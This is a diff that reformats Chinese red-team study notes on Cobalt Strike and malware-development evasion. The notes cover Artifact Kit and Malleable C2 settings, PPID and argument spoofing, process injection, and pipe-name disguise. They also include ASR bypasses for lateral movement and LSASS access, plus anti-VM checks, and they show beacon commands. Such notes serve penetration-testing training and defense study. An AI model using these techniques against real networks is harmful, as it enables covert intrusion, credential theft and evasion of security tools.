@@ -50,6 +50,7 @@ Artifact Kit 包含载荷工件的源代码，用于开发沙箱安全的工件�
 - **readfile** — 工件从磁盘读取自身并查找嵌入的 shellcode
 
 **迭代过程**:
+
 1. 使用 ThreatCheck 扫描工件，识别触发静态签名的字节
 2. 在 Ghidra/IDA 中定位对应代码
 3. 修改 Artifact Kit 源码（如改变 XOR 循环、管道名称等）
@@ -61,7 +62,7 @@ Artifact Kit 包含载荷工件的源代码，用于开发沙箱安全的工件�
 四个关键配置：
 
 | 配置 | 说明 |
-|------|------|
+| ------|------|
 | `set userwx "false"` | 反射加载器将 Beacon DLL 分配为 RW/RX 而非 RWX |
 | `set cleanup "true"` | Beacon 加载后释放反射加载器内存，移除其指示器 |
 | `set module_x64 "xpsservices.dll"` | 伪装内存区域为由合法 DLL 支持 |
@@ -97,6 +98,7 @@ AMSI (反恶意软件扫描接口) 被 PowerShell、VBScript、JavaScript、VBA 
 beacon> spawnto x64 %windir%\sysnative\dllhost.exe
 beacon> spawnto x86 %windir%\syswow64\dllhost.exe
 ```
+
 - 避免使用默认的 rundll32.exe
 - Malleable C2 中通过 `post-ex` 块的 `spawnto_x64/x86` 设置
 - PsExec 横向移动时使用 `ak-settings spawnto_x64` 覆盖
@@ -105,6 +107,7 @@ beacon> spawnto x86 %windir%\syswow64\dllhost.exe
 ```
 beacon> ppid 2704    # 设置 explorer 为父进程
 ```
+
 - 使生成的子进程看起来像合法进程的子进程
 - 通过 STARTUPINFOEX + PROC_THREAD_ATTRIBUTE_PARENT_PROCESS 实现
 
@@ -112,6 +115,7 @@ beacon> ppid 2704    # 设置 explorer 为父进程
 ```
 beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 ```
+
 - 在 PEB 中覆盖 RTL_USER_PROCESS_PARAMETERS
 - 伪造参数应与真实参数长度相同或更长
 - 不影响 runu/spawnu/runas/spawnas/post-ex jobs
@@ -121,6 +125,7 @@ beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 **策略**: 将 Beacon 迁移到符合当前上下文的进程中。
 
 **示例 — 通过浏览器进程隐身 (钓鱼场景)**:
+
 1. 通过钓鱼邮件投递武器化 Word 文档
 2. 定位正在运行的 Edge/IE/Chrome 实例
 3. 将 Beacon payload 注入浏览器进程
@@ -132,6 +137,7 @@ beacon> argue C:\Windows\system32\cmd.exe /c ping 127.0.0.1 -n 10
 beacon> inject 2796 x64 smb     # 注入到 amazon-ssm-agent.exe
 beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
 ```
+
 - 将 Beacon 隐藏在第三方服务进程中
 - 核心 Windows 进程 (services.exe, svchost.exe) 通常受保护
 
@@ -145,6 +151,7 @@ beacon> spawnto x64 %ProgramFiles%\Amazon\SSM\ssm-agent-worker.exe
 ### Named Pipes (命名管道)
 
 默认管道名:
+
 - 后渗透: `postex_####`
 - SSH agent: `postex_ssh_####`
 - SMB Beacon: `msagent_##`
@@ -155,6 +162,7 @@ post-ex {
     set pipename "totally_not_beacon, legitPipe_##";
 }
 ```
+
 - 使用合法应用程序的管道名（如 Chrome 的 "mojo"）
 - 确保 ppid 和 spawnto 与管道名上下文匹配
 
@@ -172,6 +180,7 @@ post-ex {
 ### MalDev Module 20 — 静态分析规避
 
 Microsoft Defender 静态分析关注的要素:
+
 - 导入表 (IAT) 中的敏感 API
 - 已知恶意字节序列
 - PE 头特征
@@ -262,6 +271,7 @@ FARPROC CustomGetProcAddress(HMODULE hModule, LPCSTR lpProcName) {
 ## 绕过杀毒软件 (MalDev Module 81 — Bypassing AVs)
 
 综合策略:
+
 1. **多重混淆**: 组合使用多种编码/加密
 2. **动态 API 解析**: 避免 IAT 暴露敏感 API
 3. **内存操作优化**: 避免 RWX 权限
@@ -321,11 +331,13 @@ beacon> spawnto x86 %windir%\syswow64\notepad.exe
 ```
 
 **PPID 欺骗**:
+
 - `ppid <PID>`: 设置所有后渗透命令的父进程
 - 覆盖 shell、run、execute-assembly、shspawn 等
 - 实现: STARTUPINFOEX + PROC_THREAD_ATTRIBUTE_PARENT_PROCESS
 
 **命令行伪造**:
+
 - `argue <command> <fake args>`: 伪造命令行参数
 - 实现: 覆盖 PEB 中的 RTL_USER_PROCESS_PARAMETERS
 - 限制: 不适用 runu/spawnu/runas/spawnas
@@ -358,6 +370,7 @@ stage {
     set cleanup "true";     # 清理反射加载器内存区域
 }
 ```
+
 - 防止内存扫描器发现 RWX 内存区域
 - 释放反射加载器以移除其特征
 
@@ -380,6 +393,7 @@ stage {
 ## ASR 绕过 (CRTO II Ch6 — Attack Surface Reduction)
 
 ASR 规则列表（重点关注的）:
+
 | GUID | 规则 |
 |------|------|
 | d4f940ab-... | 阻止所有 Office 应用程序创建子进程 |
@@ -421,6 +435,7 @@ End Sub
 ```
 
 **LOLBAS** — MSBuild:
+
 - msbuild.exe 在 ASR 子进程阻止规则下仍然可用
 - 从 .csproj/xml 文件执行内联 C# 代码
 - 需要将代码写入磁盘（确保之后删除）
@@ -440,8 +455,10 @@ End Sub
 ### 阻止 PsExec/WMI 绕过
 
 **PsExec 绕过**:
+
 - ASR 仅阻止 Sysinternals PsExec 实现
 - 手动创建并启动服务仍可工作
+
 ```
 beacon> cd \\wkstn-2\admin$
 beacon> upload /root/beacon-svc.exe
@@ -450,6 +467,7 @@ beacon> run sc \\wkstn-2 start RandoService
 ```
 
 **WMI 绕过**:
+
 - WmiPrvSE.exe 生成子进程被阻止
 - 使用 **SharpWMI + VBScript 事件订阅**:
   1. 通过 G2JS 生成 VBS payload
@@ -461,9 +479,11 @@ beacon> run sc \\wkstn-2 start RandoService
 
 - ASR 阻止以 PROCESS_VM_READ 权限打开 LSASS 句柄
 - **WerFault 绕过**: 将 spawnto 设置为 WerFault.exe
+
 ```
 beacon> spawnto x64 C:\Windows\System32\WerFault.exe
 ```
+
 - WerFault (Windows Error Reporting) 不被阻止访问 LSASS
 
 ---
@@ -482,6 +502,7 @@ ConvertTo-CIPolicy -BinaryFilePath SIPolicy.p7b -XmlFilePath policy.xml
 ```
 
 WDAC 信任规则类型:
+
 | 类型 | 说明 |
 |------|------|
 | Hash | 基于哈希值允许 |
@@ -577,7 +598,7 @@ code-signer {
 ### Module 73 — 反虚拟机
 
 | 技术 | 检测目标 |
-|------|----------|
+| ------|----------|
 | 注册表检查 | HKLM\HARDWARE\DESCRIPTION\System\BIOS 中的 VM 字符串 |
 | 进程检查 | VBoxService.exe, vmtoolsd.exe, vmwaretray.exe |
 | MAC 地址 | VMware 默认 00:05:69/00:0C:29/00:50:56; VirtualBox 08:00:27 |
